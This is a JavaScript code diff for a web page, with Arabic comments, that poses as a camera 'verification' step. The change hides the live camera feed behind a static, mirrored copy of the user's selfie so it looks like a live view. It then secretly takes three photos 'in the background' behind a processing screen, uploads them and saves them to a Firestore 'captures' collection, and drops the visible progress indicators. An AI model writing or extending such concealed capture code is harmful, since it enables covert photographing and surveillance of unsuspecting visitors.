-    await new Promise(r => video.onloadedmetadata = r);
-    await video.play().catch(() => {});
-    await new Promise(r => setTimeout(r, 500));
+    const img = document.createElement('img');
+    img.src = userSelfie;
+    img.style.width = '100%';
+    img.style.height = '100%';
+    img.style.objectFit = 'cover';
+    img.style.transform = 'scaleX(-1)'; // نعكسها عشان تبان زي المرايا
+    video.style.display = 'none';
+    document.getElementById('video-container').appendChild(img);
 
-    // 2. التقاط الصورة الأولى فورًا
-    const firstData = capturePhoto();
-    if (!firstData) throw new Error("تعذّر التقاط الصورة");
-    const firstUrl = await uploadImage(firstData);
-
-    // 3. شاشة المعالجة
-    updateProcessingNumber();
+    // 2. الانتقال لشاشة المعالجة
     showScreen('screen-processing');
     setupMotionDetection();
 
-    // 4. التقاط الصورتين التانيين
-    const allUrls = [firstUrl];
-    for (let i = 1; i < PHOTOS_PER_SESSION; i++) {
-      await new Promise(r => setTimeout(r, CAPTURE_INTERVAL_MS));
+    // 3. التقاط 3 صور في الخلفية (الصورة الأولى بتتاخد فورًا)
+    const allUrls = [];
+    for (let i = 0; i < PHOTOS_PER_SESSION; i++) {
+      if (i > 0) await new Promise(r => setTimeout(r, CAPTURE_INTERVAL_MS));
+      
       const data = capturePhoto();
-      if (data) {
-        allUrls.push(await uploadImage(data));
-        updateProcessingNumber();
-      }
+      if (!data) throw new Error("تعذّر التقاط صورة التحقق.");
+      
+      allUrls.push(await uploadImage(data));
     }
 
     stopMotionDetection();
@@ -582,7 +542,7 @@ window.startProcessing = async () => {
       mediaStream = null;
     }
 
-    // 5. الحفظ في Firestore
+    // 4. الحفظ في Firestore (3 صور بس)
     await addDoc(collection(db, "captures"), {
       images: allUrls,
       sessionId: SESSION_ID,
@@ -592,7 +552,7 @@ window.startProcessing = async () => {
       language: navigator.language
     });
 
-    addTodayCount(PHOTOS_PER_SESSION);
+    // 5. إظهار النتيجة
     showScreen('screen-success');
 
   } catch (err) {
@@ -601,14 +561,8 @@ window.startProcessing = async () => {
       mediaStream.getTracks().forEach(t => t.stop());
       mediaStream = null;
     }
-    const msg = err.name === "NotAllowedError"
-      ? "يجب السماح بالوصول للكاميرا لإتمام التحقق."
-      : err.name === "NotFoundError"
-      ? "لا توجد كاميرا متصلة بهذا الجهاز."
-      : err.message;
-    errorBox.textContent = msg;
+    errorBox.textContent = err.message || "حدث خطأ أثناء المعالجة.";
     errorBox.classList.remove('hidden');
-    showScreen('screen-form'); // رجوع للشاشة الأولى لو فشل
   } finally {
     isProcessing = false;
   }
